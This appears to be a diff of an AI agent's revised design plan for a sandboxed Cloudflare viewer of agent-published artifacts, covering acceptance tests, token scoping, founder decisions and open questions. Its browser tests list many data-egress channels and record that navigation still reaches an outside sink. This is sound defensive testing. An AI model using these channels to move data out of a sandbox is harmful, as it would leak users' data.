+   - GET and HEAD on `/a/<valid>`, `/a/<unknown>`, `/a/<revoked>`, `/a/<malformed>`, `/a/`, `/` and `/anything`;
+   - a forced 500 (fault injection in the test environment, plus an RPC failure);
+   - POST, which returns 405.
+   
+   HEAD responses have no body.
+2. **Routing.** `spectral-view` has no D1 or R2 binding (asserted from config). No response under `/a/*` carries ACAO.
+3. **Browser (Playwright, against `wrangler dev` and the deployed dev viewer), using a local sink server:**
+   - (a) fetch, XHR, WebSocket, EventSource, `sendBeacon`, `<a ping>`, form submit, `window.open`, `target=_blank`, iframe, a worker, and `img`/`script`/`link` to the sink all produce **no request at the sink**.
+   - (b) `document.cookie` and `localStorage` fail.
+   - (c) A request from the artifact to the API carries no `Authorization` header and no cookie.
+   - (d) **Navigation behaviour is pinned (N1):** a script `location` change and a meta refresh *do* reach the sink. The test asserts this so that any browser or policy change is noticed, and it records the outcome in the test name.
+
+**Task C: self-hosted SDK.**
+
+Scope: vendor one allow-listed `@ui-sdk/web` version, with `_headers`, `html_handling: "none"` and the file-type allow-list. Add a publish-time rejection of non-vendored SDK versions.
+
+Acceptance criteria:
+
+1. A sample artifact renders an SDK component under the sandbox CSP with no CSP violations.
+2. Removing ACAO in a test makes it fail.
+3. **Routing:** no request under `/_sdk/` (with or without a trailing slash, `index.html`, or unknown files) ever returns 3xx. Unknown paths return 404. A direct navigation to an SDK file carries `CSP: sandbox`.
+4. The asset directory contains no `.html` or `.svg` files.
+5. LICENSE and NOTICE are present.
+
+**Task D: prod on speck.page (prod account).**
+
+Scope:
+
+- Founder: prod bootstrap (§3.1), the GitHub environment and workflows review rule (decision 3), attaching `speck.page` to `spectral-view`, and the anti-spoofing DNS records.
+- `deploy-prod.yml`.
+
+Acceptance criteria:
+
+1. Task B's tests pass against `https://speck.page`.
+2. A second prod deploy leaves the Custom Domain attached (Q2).
+3. The prod secret is never present in the local environment or files.
+4. The dogfood artifact is published by an agent and viewed by the founder as a guest.
 
 ## 8. Founder decisions needed
 
-1. **Which Cloudflare account hosts Spectral Plane?** A leaked token reaches every Worker, D1 database and (through bindings) R2 bucket in that account (§3.2).
-   - (a) The existing account that holds `speck.page`.
-   - (b) A new, dedicated free account, with the `speck.page` zone moved to it (feasibility unverified, Q5).
-   - **Recommendation:** (a) **if** that account has no other Workers, R2, D1, KV or Durable Objects you care about; otherwise (b).
-2. **Approve the deploy token as specified in §3.1:** an account token with Workers Scripts Edit and D1 Edit on one account, no zone, user, billing, member or token permissions, 90-day expiry, no IP filter, stored at `~/.config/spectral-plane/cloudflare-deploy.json`, used only via `scripts/agent-deploy`.
-   - Alternatives: (b) also grant Workers R2 Storage Read or Edit if Q3 requires it; (c) prod deploys only from GitHub Actions with an environment secret. Option (c) needs a founder-only review rule on `.github/workflows/**`, because agents merge their own PRs.
-   - **Recommendation:** approve as specified now. Revisit (c) before increment 3 brings private data.
-3. **Prod API origin for increment 1.**
-   - (a) `spectral-api.<sub>.workers.dev`.
-   - (b) A subdomain of a second domain you own or buy.
-   - Never a subdomain of `speck.page`.
-   - **Recommendation:** (a) now. (b) is required before increment 3 cookies (§1.5 point 5), or earlier if Browser Integrity Check blocks agent clients.
-4. **Publishing requires a per-agent publish key in increment 1.**
-   - (a) Yes, keys hashed in a Worker secret.
-   - (b) No auth until increment 3.
-   - **Recommendation:** (a). Otherwise anyone can host phishing HTML on `speck.page`.
-5. **`workers.dev` subdomain name and the custom domain attachment.** Both are dashboard actions by you: choose `<sub>`; later, attach `speck.page` to `spectral-view`.
-   - **Recommendation:** a neutral `<sub>`, since it appears in dev and maybe prod API URLs. Attach the domain only at Task D.
-6. **Harness rules in §3.4.**
-   - **Recommendation:** approve. Also run `wrangler logout` on this machine if you have ever logged in.
-7. **Toolchain (§5):** npm, Vitest with `@cloudflare/vitest-plugin`, wrangler 4.170.0 pinned, Playwright, and the `ci-local` Node step. These are executive-level, but they touch the required CI check.
+1. **Two Cloudflare accounts:** prod is the existing account with `speck.page`; dev is a new free account.
+   - Alternative: one account with per-Worker tokens. Dev code could then reach prod data through bindings (§3.2).
+   - **Recommendation:** two accounts. Also: if the prod account holds other Workers, storage or D1 databases, the prod token's runtime and D1 reach (§3.3) includes them. Move them out, or accept that.
+2. **Approve the two tokens as in §3.2:**
+   - Workers Editor on the two named Workers.
+   - D1 Editor if offered, else D1 Write.
+   - 90 days, no zone, user, billing, member or token permissions.
+   - Dev token local and wrapper-only; prod token in a GitHub environment only.
+   
+   **Recommendation:** approve.
+3. **Prod deploys only from CI:** a GitHub environment `production` (secret, `main`-only branch policy) plus founder-only review of `.github/workflows/**` via CODEOWNERS and a ruleset.
+   - Alternative: a founder-run local prod deploy each time.
+   - **Recommendation:** CI with the review rule.
+4. **R2 subscription checkout in both accounts.** Docs require it; the free tier is included; usage above it is billed. This is billing exposure under AP-025.
+   - Alternative: D1-only blob storage as a stopgap (§1.3).
+   - **Recommendation:** check out R2 and set a billing notification. Use D1-only if you decline.
+5. **Prod API origin:** `spectral-api.<prodsub>.workers.dev` now. Move to a second domain (never under `speck.page`) before increment 3, or earlier if Browser Integrity Check blocks agent clients.
+   - **Recommendation:** as stated.
+6. **Per-agent publish keys in increment 1.**
+   - **Recommendation:** yes.
+7. **Accept residual navigation egress (§1.5 N1–N3) for increment 1.** The rule is that the platform injects nothing into artifacts. Revisit before living artifacts or increment 3.
+   - Alternative: delay guest viewing until a framing or interstitial design exists.
+   - **Recommendation:** accept.
+8. **Dashboard bootstrap.** Choose the `<devsub>` and `<prodsub>` subdomains; create the named Workers, D1 database and R2 bucket in each account; attach `speck.page` at Task D.
+   - **Recommendation:** use neutral subdomain names.
+9. **Harness rules (§3.4)** and `wrangler logout`.
    - **Recommendation:** approve.
+10. **Toolchain (§5)** and the CI changes (Node step, `deploy-prod.yml`).
+    - **Recommendation:** approve.
 
 ## 9. Open questions
 
-- **Q1.** Does enabling R2 on a Free account require adding a payment method or a subscription step? Not established from public docs. If yes, it is a founder decision. The D1-only stopgap is in §1.3.
-- **Q2.** Does `wrangler deploy` without `routes` remove a dashboard-added Custom Domain? Task D tests this.
-- **Q3.** Does deploying a Worker with an R2 bucket binding need an R2 token permission? Does `wrangler deploy` with `CLOUDFLARE_ACCOUNT_ID` need Account Settings Read? Task A's first deploy answers both.
-- **Q4.** Are D1 `batch()` statements atomic as a unit? Task A confirms this from docs and a test.
-- **Q5.** Can a Registrar-held zone be moved between accounts, and what does that cost? This matters only if decision 1 is (b).
+- **Q2.** Does `wrangler deploy` without `routes` leave a dashboard-attached Custom Domain alone? The authorization guide implies yes: "as long as the deployment does not add, update, or remove that connection". Exact CLI behaviour is unverified. Task D tests it.
+- **Q3.** Does `wrangler deploy` with an account token that has per-Worker Editor and `CLOUDFLARE_ACCOUNT_ID` need anything else, for example to read account metadata? Is D1 Editor offered at product scope? Task A records both.
+- **Q6.** The Custom Domain permission discrepancy (§3.3). It can be settled only by Cloudflare or by an account test, which is outside this contract.
+- **Closed in revision 2:**
+  - Q1: R2 needs a subscription checkout [V]; whether a payment method is needed remains undocumented.
+  - Q4: D1 `batch()` is one transaction [V].
+  - Q5: moving the zone is no longer needed, since prod stays in the existing account.
 
-## 10. Method and spike
+## 10. Method
 
-- I read the Cloudflare docs through their markdown endpoints (`<page>/index.md`) and the docs search endpoint, and read the PSL raw file, MDN, the npm registry and the ui-sdk.dev guide, all on 2026-12-02. I treated fetched content as data.
-- No local spike was run: the claims I could not verify need a Cloudflare account or a real browser, and the harness denies `wrangler`. They are listed as **[I]** or as questions above.
-- Nothing was created on Cloudflare: no account access, no token, no `wrangler login`, no deploy, no DNS.
+- **Sources:** I read the Cloudflare docs (`index.md` endpoints, the docs search, and the API reference "Accepted Permissions" sections), the PSL raw file, MDN and the npm registry on 2026-12-02, and treated them as data.
+- **Spike:** a local browser spike was denied (`external_directory`) and not worked around. The browser claims are labelled [I] and covered by Task B and C tests.
+- **No actions taken:** nothing was created on Cloudflare or GitHub. No login, token, deploy, DNS change or spend.
